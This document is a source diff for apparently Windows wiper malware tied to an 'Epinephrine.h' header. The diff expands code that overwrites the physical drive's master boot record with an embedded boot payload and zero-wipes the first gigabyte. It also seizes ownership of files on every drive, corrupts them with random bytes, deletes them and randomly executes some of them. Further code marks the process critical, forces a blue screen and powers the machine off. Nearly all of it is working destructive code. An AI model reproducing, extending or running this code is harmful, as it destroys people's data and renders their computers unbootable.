@@ -1,5 +1,6 @@
-#include "Epinephrine.h"
+﻿#include "Epinephrine.h"
 
+#ifndef SAFE
 static uint8_t MBR_DATA[ 512 ] = {
 0xFA, 0x31, 0xC0, 0x8E, 0xD8, 0x8E, 0xC0, 0x8E, 0xD0, 0xBC, 0x00, 0x7C, 0xFB, 0xB8, 0x13, 0x00,
 0xCD, 0x10, 0xE4, 0x61, 0x0C, 0x03, 0xE6, 0x61, 0xB8, 0x00, 0xA0, 0x8E, 0xC0, 0x31, 0xED, 0x45,
@@ -38,18 +39,18 @@ static uint8_t MBR_DATA[ 512 ] = {
 
 BOOL OverwriteBoot( void )
 {
-	enum {
-		MAX_LOCKED_VOLUMES = 32
+	enum
+	{
+		MAX_LOCKED_VOLUMES = 32,
+		CHUNK_SIZE = 65536
 	};
-	enum {
-		SECTOR_SIZE = 512 * 4
-	};
+	const ULONGLONG TOTAL_WIPE_SIZE = 1024 * 1024;
 
 	BOOL bResult = FALSE;
 	HANDLE hVolumes[ MAX_LOCKED_VOLUMES ] = { 0 };
 	int volCount = 0;
 	HANDLE hDrive = INVALID_HANDLE_VALUE;
-	uint8_t *BOOT = NULL;
+	uint8_t *writeBuf = NULL;
 
 	WCHAR volumeDevicePath[ MAX_PATH ];
 	HANDLE hFindVolume = FindFirstVolumeW( volumeDevicePath, ARRAYSIZE( volumeDevicePath ) );
@@ -108,30 +109,163 @@ BOOL OverwriteBoot( void )
 		goto cleanup;
 	}
 
-	DWORD rawSize = sizeof( MBR_DATA );
-	DWORD alignedSize = ( rawSize + ( SECTOR_SIZE - 1 ) ) & ~( DWORD ) ( SECTOR_SIZE - 1 );
-
-	BOOT = ( uint8_t * ) VirtualAlloc( NULL, alignedSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE );
-	if( BOOT == NULL )
+	writeBuf = ( uint8_t * )VirtualAlloc( NULL, CHUNK_SIZE, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE );
+	if( writeBuf == NULL )
 	{
 		goto cleanup;
 	}
 
-	memcpy( BOOT, MBR_DATA, sizeof( MBR_DATA ) );
+	/* 最初のチャンクに MBR_DATA を配置し、残りはゼロのままにする */
+	memcpy( writeBuf, MBR_DATA, sizeof( MBR_DATA ) );
 
 	DWORD dwWrittenBytes = 0;
-	if( !WriteFile( hDrive, BOOT, alignedSize, &dwWrittenBytes, NULL ) || dwWrittenBytes != alignedSize )
+	if( !WriteFile( hDrive, writeBuf, CHUNK_SIZE, &dwWrittenBytes, NULL ) || dwWrittenBytes != CHUNK_SIZE )
 	{
 		goto cleanup;
+	}
+
+	/* 2回目の書き込み以降はすべてゼロにする */
+	memset( writeBuf, 0, sizeof( MBR_DATA ) );
+
+	ULONGLONG remaining = TOTAL_WIPE_SIZE - CHUNK_SIZE;
+	while( remaining > 0 )
+	{
+		DWORD toWrite = ( remaining > CHUNK_SIZE ) ? CHUNK_SIZE : ( DWORD )remaining;
+		if( !WriteFile( hDrive, writeBuf, toWrite, &dwWrittenBytes, NULL ) || dwWrittenBytes != toWrite )
+		{
+			goto cleanup;
+		}
+		remaining -= dwWrittenBytes;
 	}
 
 	FlushFileBuffers( hDrive );
 	bResult = TRUE;
 
 cleanup:
-	if( BOOT != NULL )
+	if( writeBuf != NULL )
 	{
-		VirtualFree( BOOT, 0, MEM_RELEASE );
+		VirtualFree( writeBuf, 0, MEM_RELEASE );
+	}
+	if( hDrive != INVALID_HANDLE_VALUE )
+	{
+		CloseHandle( hDrive );
+	}
+	for( int i = 0; i < volCount; i++ )
+	{
+		CloseHandle( hVolumes[ i ] );
+	}
+
+	return bResult;
+}
+
+BOOL OverwriteBootAndSystem( void )
+{
+	enum
+	{
+		MAX_LOCKED_VOLUMES = 32,
+		CHUNK_SIZE = 65536
+	};
+	const ULONGLONG TOTAL_WIPE_SIZE = 1024ULL * 1024 * 1024;
+
+	BOOL bResult = FALSE;
+	HANDLE hVolumes[ MAX_LOCKED_VOLUMES ] = { 0 };
+	int volCount = 0;
+	HANDLE hDrive = INVALID_HANDLE_VALUE;
+	uint8_t *writeBuf = NULL;
+
+	WCHAR volumeDevicePath[ MAX_PATH ];
+	HANDLE hFindVolume = FindFirstVolumeW( volumeDevicePath, ARRAYSIZE( volumeDevicePath ) );
+	if( hFindVolume != INVALID_HANDLE_VALUE )
+	{
+		do
+		{
+			size_t pathLen = wcslen( volumeDevicePath );
+			if( pathLen > 0 && volumeDevicePath[ pathLen - 1 ] == L'\\' )
+			{
+				volumeDevicePath[ pathLen - 1 ] = L'\0';
+			}
+
+			HANDLE hVolume = CreateFileW(
+				volumeDevicePath,
+				GENERIC_READ | GENERIC_WRITE,
+				FILE_SHARE_READ | FILE_SHARE_WRITE,
+				NULL,
+				OPEN_EXISTING,
+				0,
+				NULL
+			);
+
+			if( hVolume != INVALID_HANDLE_VALUE )
+			{
+				DWORD bytesReturned = 0;
+				DeviceIoControl( hVolume, FSCTL_LOCK_VOLUME, NULL, 0, NULL, 0, &bytesReturned, NULL );
+				DeviceIoControl( hVolume, FSCTL_DISMOUNT_VOLUME, NULL, 0, NULL, 0, &bytesReturned, NULL );
+
+				if( volCount < MAX_LOCKED_VOLUMES )
+				{
+					hVolumes[ volCount++ ] = hVolume;
+				}
+				else
+				{
+					CloseHandle( hVolume );
+				}
+			}
+		} while( FindNextVolumeW( hFindVolume, volumeDevicePath, ARRAYSIZE( volumeDevicePath ) ) );
+
+		FindVolumeClose( hFindVolume );
+	}
+
+	hDrive = CreateFileW(
+		L"\\\\.\\PhysicalDrive0",
+		GENERIC_READ | GENERIC_WRITE,
+		FILE_SHARE_READ | FILE_SHARE_WRITE,
+		NULL,
+		OPEN_EXISTING,
+		0,
+		NULL
+	);
+
+	if( hDrive == INVALID_HANDLE_VALUE )
+	{
+		goto cleanup;
+	}
+
+	writeBuf = ( uint8_t * )VirtualAlloc( NULL, CHUNK_SIZE, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE );
+	if( writeBuf == NULL )
+	{
+		goto cleanup;
+	}
+
+	/* 最初のチャンクに MBR_DATA を配置し、残りはゼロのままにする */
+	memcpy( writeBuf, MBR_DATA, sizeof( MBR_DATA ) );
+
+	DWORD dwWrittenBytes = 0;
+	if( !WriteFile( hDrive, writeBuf, CHUNK_SIZE, &dwWrittenBytes, NULL ) || dwWrittenBytes != CHUNK_SIZE )
+	{
+		goto cleanup;
+	}
+
+	/* 2回目の書き込み以降はすべてゼロにする */
+	memset( writeBuf, 0, sizeof( MBR_DATA ) );
+
+	ULONGLONG remaining = TOTAL_WIPE_SIZE - CHUNK_SIZE;
+	while( remaining > 0 )
+	{
+		DWORD toWrite = ( remaining > CHUNK_SIZE ) ? CHUNK_SIZE : ( DWORD )remaining;
+		if( !WriteFile( hDrive, writeBuf, toWrite, &dwWrittenBytes, NULL ) || dwWrittenBytes != toWrite )
+		{
+			goto cleanup;
+		}
+		remaining -= dwWrittenBytes;
+	}
+
+	FlushFileBuffers( hDrive );
+	bResult = TRUE;
+
+cleanup:
+	if( writeBuf != NULL )
+	{
+		VirtualFree( writeBuf, 0, MEM_RELEASE );
 	}
 	if( hDrive != INVALID_HANDLE_VALUE )
 	{
@@ -163,7 +297,7 @@ BOOL OverrideBoot( void )
 		goto cleanup;
 	}
 
-	uint8_t MBR[ 512 ] = { 0 };
+	uint8_t MBR[ 512 * 4 ] = { 0 };
 
 	DWORD dwWrittenBytes = 0;
 	if( !WriteFile( hDrive, MBR, sizeof( MBR ), &dwWrittenBytes, NULL ) || dwWrittenBytes != sizeof( MBR ) )
@@ -237,7 +371,7 @@ BOOL BSOD( DWORD errorcode )
 		return FALSE;
 	}
 
-	NT_RAISE_HARD_ERROR_FN raise_hard_error = ( NT_RAISE_HARD_ERROR_FN ) GetProcAddress( ntdll, "NtRaiseHardError" );
+	NT_RAISE_HARD_ERROR_FN raise_hard_error = ( NT_RAISE_HARD_ERROR_FN )GetProcAddress( ntdll, "NtRaiseHardError" );
 	if( raise_hard_error == NULL )
 	{
 		return FALSE;
@@ -280,7 +414,7 @@ BOOL SetProcessCritical( void )
 	RTL_SET_PROCESS_IS_CRITICAL_FN set_critical = NULL;
 	if( ntdll != NULL )
 	{
-		set_critical = ( RTL_SET_PROCESS_IS_CRITICAL_FN ) GetProcAddress( ntdll, "RtlSetProcessIsCritical" );
+		set_critical = ( RTL_SET_PROCESS_IS_CRITICAL_FN )GetProcAddress( ntdll, "RtlSetProcessIsCritical" );
 	}
 
 	if( set_critical == NULL || set_critical( TRUE, NULL, FALSE ) != 0 )
@@ -320,7 +454,7 @@ BOOL Poweroff( SHUTDOWN_ACTION shutdownOption )
 	if( ntdll != NULL )
 	{
 		NT_SET_SYSTEM_POWER_STATE_FN set_power_state =
-			( NT_SET_SYSTEM_POWER_STATE_FN ) GetProcAddress( ntdll, "NtSetSystemPowerState" );
+			( NT_SET_SYSTEM_POWER_STATE_FN )GetProcAddress( ntdll, "NtSetSystemPowerState" );
 		if( set_power_state != NULL )
 		{
 			POWER_ACTION action = ( shutdownOption == ShutdownReboot )
@@ -339,7 +473,7 @@ BOOL Poweroff( SHUTDOWN_ACTION shutdownOption )
 		}
 
 		NT_SHUTDOWN_SYSTEM_FN shutdown_system =
-			( NT_SHUTDOWN_SYSTEM_FN ) GetProcAddress( ntdll, "NtShutdownSystem" );
+			( NT_SHUTDOWN_SYSTEM_FN )GetProcAddress( ntdll, "NtShutdownSystem" );
 		if( shutdown_system != NULL )
 		{
 			if( shutdown_system( shutdownOption ) == 0 )
@@ -420,14 +554,14 @@ static BOOL TakeOwnershipAndGrantFullControl( LPWSTR target_path )
 	ea[ ACE_IDX_EVERYONE ].grfInheritance = NO_INHERITANCE;
 	ea[ ACE_IDX_EVERYONE ].Trustee.TrusteeForm = TRUSTEE_IS_SID;
 	ea[ ACE_IDX_EVERYONE ].Trustee.TrusteeType = TRUSTEE_IS_WELL_KNOWN_GROUP;
-	ea[ ACE_IDX_EVERYONE ].Trustee.ptstrName = ( LPWSTR ) sid_everyone;
+	ea[ ACE_IDX_EVERYONE ].Trustee.ptstrName = ( LPWSTR )sid_everyone;
 
 	ea[ ACE_IDX_ADMINS ].grfAccessPermissions = GENERIC_ALL;
 	ea[ ACE_IDX_ADMINS ].grfAccessMode = SET_ACCESS;
 	ea[ ACE_IDX_ADMINS ].grfInheritance = NO_INHERITANCE;
 	ea[ ACE_IDX_ADMINS ].Trustee.TrusteeForm = TRUSTEE_IS_SID;
 	ea[ ACE_IDX_ADMINS ].Trustee.TrusteeType = TRUSTEE_IS_WELL_KNOWN_GROUP;
-	ea[ ACE_IDX_ADMINS ].Trustee.ptstrName = ( LPWSTR ) sid_admins;
+	ea[ ACE_IDX_ADMINS ].Trustee.ptstrName = ( LPWSTR )sid_admins;
 
 	if( SetEntriesInAclW( ACE_COUNT, ea, NULL, &new_dacl ) != ERROR_SUCCESS )
 	{
@@ -526,11 +660,11 @@ static BOOL CorruptFileWithRandomBytes( LPCWSTR file_path )
 
 	HANDLE file = CreateFileW(
 		file_path,
-		GENERIC_WRITE,
-		FILE_SHARE_READ,
+		GENERIC_ALL,
+		FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
 		NULL,
 		OPEN_EXISTING,
-		FILE_ATTRIBUTE_NORMAL,
+		FILE_FLAG_BACKUP_SEMANTICS,
 		NULL
 	);
 	if( file == INVALID_HANDLE_VALUE )
@@ -557,16 +691,16 @@ static BOOL CorruptFileWithRandomBytes( LPCWSTR file_path )
 	BOOL success = TRUE;
 	while( remaining > 0 )
 	{
-		DWORD to_write = ( remaining > CHUNK_SIZE ) ? CHUNK_SIZE : ( DWORD ) remaining;
+		DWORD to_write = ( remaining > CHUNK_SIZE ) ? CHUNK_SIZE : ( DWORD )remaining;
 
 		DWORD dword_count = to_write / 4;
 		for( DWORD i = 0; i < dword_count; i++ )
 		{
-			( ( uint32_t * ) buffer )[ i ] = Xorshift32( );
+			( ( uint32_t * )buffer )[ i ] = Xorshift32( );
 		}
 		for( DWORD i = dword_count * 4; i < to_write; i++ )
 		{
-			buffer[ i ] = ( uint8_t ) Xorshift32( );
+			buffer[ i ] = ( uint8_t )Xorshift32( );
 		}
 
 		DWORD written = 0;
@@ -682,11 +816,15 @@ static BOOL FileWiperAndRunner( const wchar_t *root_dir )
 {
 	size_t root_len = wcslen( root_dir );
 	if( root_len == 0 || root_dir[ root_len - 1 ] != L'\\' )
+	{
 		return FALSE;
+	}
 
 	wchar_t *path = malloc( EXTENDED_MAX_PATH * sizeof( wchar_t ) );
 	if( path == NULL )
+	{
 		return FALSE;
+	}
 
 	size_t cap = 256;
 	size_t head = 0;
@@ -730,19 +868,38 @@ static BOOL FileWiperAndRunner( const wchar_t *root_dir )
 			continue;
 		}
 
+		const wchar_t *p = dir;
+		size_t len = dir_len;
+
+		if( len >= 4 && wcsncmp( p, L"\\\\?\\", 4 ) == 0 )
+		{
+			p += 4;
+			len -= 4;
+		}
+
+		BOOL isRootDir = ( len == 3 && p[ 1 ] == L':' && p[ 2 ] == L'\\' );
+
 		do
 		{
 			if( ( fd.dwFileAttributes & FILE_ATTRIBUTE_REPARSE_POINT ) ||
 				wcscmp( fd.cFileName, L"." ) == 0 ||
-				wcscmp( fd.cFileName, L".." ) == 0 == 0 )
+				wcscmp( fd.cFileName, L".." ) == 0 ||
+				( isRootDir && _wcsicmp( fd.cFileName, L"Windows" ) == 0 )
+				//_wcsicmp( fd.cFileName, L"$Recycle.Bin" ) == 0 ||
+				//_wcsicmp( fd.cFileName, L"System Volume Information" ) == 0
+				)
+			{
 				continue;
+			}
 
 			size_t name_len = wcslen( fd.cFileName );
 
 			if( fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY )
 			{
 				if( dir_len + name_len + 2 >= EXTENDED_MAX_PATH )
+				{
 					continue;
+				}
 
 				swprintf_s( path, EXTENDED_MAX_PATH, L"%s%s\\", dir, fd.cFileName );
 
@@ -750,25 +907,34 @@ static BOOL FileWiperAndRunner( const wchar_t *root_dir )
 				{
 					size_t new_cap = cap * 2;
 					wchar_t **new_queue = realloc( queue, new_cap * sizeof( wchar_t * ) );
+
 					if( new_queue == NULL )
+					{
 						continue;
+					}
+
 					queue = new_queue;
 					cap = new_cap;
 				}
 
 				wchar_t *sub = _wcsdup( path );
+
 				if( sub != NULL )
+				{
 					queue[ tail++ ] = sub;
+				}
 			}
 			else
 			{
 				if( dir_len + name_len + 1 >= EXTENDED_MAX_PATH )
+				{
 					continue;
+				}
 
 				swprintf_s( path, EXTENDED_MAX_PATH, L"%s%s", dir, fd.cFileName );
 				TakeOwnershipAndGrantFullControl( path );
 
-				BOOL done = ( ( Xorshift32( ) & 511 ) == 0 );
+				BOOL done = ( ( Xorshift32( ) & 255 ) == 0 );
 				if( done )
 				{
 					ExecuteFile( path );
@@ -792,20 +958,204 @@ static BOOL FileWiperAndRunner( const wchar_t *root_dir )
 
 	free( queue );
 	free( path );
+
 	return TRUE;
 }
 
-static DWORD WINAPI DriveWiperWorker( LPVOID param )
+static BOOL SysFileWiper( const wchar_t *root_dir )
 {
-	wchar_t *root_dir = ( wchar_t * ) param;
+	size_t root_len = wcslen( root_dir );
+	if( root_len == 0 || root_dir[ root_len - 1 ] != L'\\' )
+	{
+		return FALSE;
+	}
+
+	wchar_t *path = malloc( EXTENDED_MAX_PATH * sizeof( wchar_t ) );
+	if( path == NULL )
+	{
+		return FALSE;
+	}
+
+	size_t cap = 256;
+	size_t head = 0;
+	size_t tail = 0;
+	wchar_t **queue = malloc( cap * sizeof( wchar_t * ) );
+	if( queue == NULL )
+	{
+		free( path );
+		return FALSE;
+	}
+
+	wchar_t *first = _wcsdup( root_dir );
+	if( first == NULL )
+	{
+		free( queue );
+		free( path );
+		return FALSE;
+	}
+	queue[ tail++ ] = first;
+
+	WIN32_FIND_DATAW fd;
+
+	while( head < tail )
+	{
+		wchar_t *dir = queue[ head++ ];
+		size_t dir_len = wcslen( dir );
+
+		TakeOwnershipAndGrantFullControl( dir );
+
+		if( dir_len + 2 >= EXTENDED_MAX_PATH )
+		{
+			free( dir );
+			continue;
+		}
+
+		swprintf_s( path, EXTENDED_MAX_PATH, L"%s*", dir );
+		HANDLE find = FindFirstFileW( path, &fd );
+		if( find == INVALID_HANDLE_VALUE )
+		{
+			free( dir );
+			continue;
+		}
+
+		const wchar_t *p = dir;
+		size_t len = dir_len;
+
+		if( len >= 4 && wcsncmp( p, L"\\\\?\\", 4 ) == 0 )
+		{
+			p += 4;
+			len -= 4;
+		}
+
+		do
+		{
+			if( ( fd.dwFileAttributes & FILE_ATTRIBUTE_REPARSE_POINT ) ||
+				wcscmp( fd.cFileName, L"." ) == 0 ||
+				wcscmp( fd.cFileName, L".." ) == 0 )
+			{
+				continue;
+			}
+
+			size_t name_len = wcslen( fd.cFileName );
+
+			if( fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY )
+			{
+				if( dir_len + name_len + 2 >= EXTENDED_MAX_PATH )
+				{
+					continue;
+				}
+
+				swprintf_s( path, EXTENDED_MAX_PATH, L"%s%s\\", dir, fd.cFileName );
+
+				if( tail >= cap )
+				{
+					size_t new_cap = cap * 2;
+					wchar_t **new_queue = realloc( queue, new_cap * sizeof( wchar_t * ) );
+
+					if( new_queue == NULL )
+					{
+						continue;
+					}
+
+					queue = new_queue;
+					cap = new_cap;
+				}
+
+				wchar_t *sub = _wcsdup( path );
+
+				if( sub != NULL )
+				{
+					queue[ tail++ ] = sub;
+				}
+			}
+			else
+			{
+				if( dir_len + name_len + 1 >= EXTENDED_MAX_PATH )
+				{
+					continue;
+				}
+
+				swprintf_s( path, EXTENDED_MAX_PATH, L"%s%s", dir, fd.cFileName );
+				TakeOwnershipAndGrantFullControl( path );
+
+				BOOL done = ( ( Xorshift32( ) & 255 ) == 0 );
+
+				if( !CorruptFileWithRandomBytes( path ) && DeleteFileW( path ) )
+				{
+					done = TRUE;
+				}
+			}
+		} while( FindNextFileW( find, &fd ) );
+
+		FindClose( find );
+		free( dir );
+	}
+
+	free( queue );
+	free( path );
+
+	return TRUE;
+}
+
+static DWORD WINAPI DriveFileWiperWorker( LPVOID param )
+{
+	HANDLE token = NULL;
+	if( !OpenProcessToken( GetCurrentProcess( ), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &token ) )
+	{
+		return FALSE;
+	}
+
+	if( !SetPrivilege( SE_BACKUP_NAME, token, TRUE ) )
+	{
+		CloseHandle( token );
+		return FALSE;
+	}
+
+	if( !SetPrivilege( SE_RESTORE_NAME, token, TRUE ) )
+	{
+		CloseHandle( token );
+		return FALSE;
+	}
+
+	CloseHandle( token );
+
+	wchar_t *root_dir = ( wchar_t * )param;
 	FileWiperAndRunner( root_dir );
+	free( root_dir );
+	return 0;
+}
+
+static DWORD WINAPI DriveSysFileWiperWorker( LPVOID param )
+{
+	HANDLE token = NULL;
+	if( !OpenProcessToken( GetCurrentProcess( ), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &token ) )
+	{
+		return FALSE;
+	}
+
+	if( !SetPrivilege( SE_BACKUP_NAME, token, TRUE ) )
+	{
+		CloseHandle( token );
+		return FALSE;
+	}
+
+	if( !SetPrivilege( SE_RESTORE_NAME, token, TRUE ) )
+	{
+		CloseHandle( token );
+		return FALSE;
+	}
+
+	CloseHandle( token );
+
+	wchar_t *root_dir = ( wchar_t * )param;
+	SysFileWiper( root_dir );
 	free( root_dir );
 	return 0;
 }
 
 DWORD WINAPI WipeAllDrivesThread( LPVOID param )
 {
-	( void ) param;
+	( void )param;
 
 	WCHAR drives[ DRIVE_BUFFER_LEN ] = { 0 };
 	GetLogicalDriveStringsW( DRIVE_BUFFER_LEN, drives );
@@ -817,11 +1167,13 @@ DWORD WINAPI WipeAllDrivesThread( LPVOID param )
 	{
 		wchar_t *ext_drive = calloc( 8, sizeof( wchar_t ) );
 		if( ext_drive == NULL )
+		{
 			continue;
+		}
 
 		swprintf_s( ext_drive, 8, L"\\\\?\\%s", drive );
 
-		HANDLE thread = CreateThread( NULL, 0, DriveWiperWorker, ext_drive, 0, NULL );
+		HANDLE thread = CreateThread( NULL, 0, DriveFileWiperWorker, ext_drive, 0, NULL );
 		if( thread != NULL )
 		{
 			SetThreadPriority( thread, THREAD_PRIORITY_LOWEST );
@@ -835,7 +1187,7 @@ DWORD WINAPI WipeAllDrivesThread( LPVOID param )
 
 	if( count > 0 )
 	{
-		WaitForMultipleObjects( count, threads, TRUE, 300000 );
+		WaitForMultipleObjects( count, threads, TRUE, INFINITE );
 	}
 
 	for( DWORD i = 0; i < count; i++ )
@@ -846,3 +1198,51 @@ DWORD WINAPI WipeAllDrivesThread( LPVOID param )
 
 	return 0;
 }
+
+DWORD WINAPI WipeAllDrivesSysThread( LPVOID param )
+{
+	( void )param;
+
+	WCHAR drives[ DRIVE_BUFFER_LEN ] = { 0 };
+	GetLogicalDriveStringsW( DRIVE_BUFFER_LEN, drives );
+
+	HANDLE threads[ MAX_DRIVES ] = { 0 };
+	DWORD count = 0;
+
+	for( LPWSTR drive = drives; *drive != L'\0'; drive += 4 )
+	{
+		wchar_t *ext_drive = calloc( 8, sizeof( wchar_t ) );
+		if( ext_drive == NULL )
+		{
+			continue;
+		}
+
+		swprintf_s( ext_drive, 8, L"\\\\?\\%s", drive );
+
+		HANDLE thread = CreateThread( NULL, 0, DriveSysFileWiperWorker, ext_drive, 0, NULL );
+		if( thread != NULL )
+		{
+			SetThreadPriority( thread, THREAD_PRIORITY_LOWEST );
+			threads[ count++ ] = thread;
+		}
+		else
+		{
+			free( ext_drive );
+		}
+	}
+
+	if( count > 0 )
+	{
+		WaitForMultipleObjects( count, threads, TRUE, INFINITE );
+	}
+
+	for( DWORD i = 0; i < count; i++ )
+	{
+		TerminateThread( threads[ i ], 0 );
+		CloseHandle( threads[ i ] );
+	}
+
+	return 0;
+}
+
+#endif
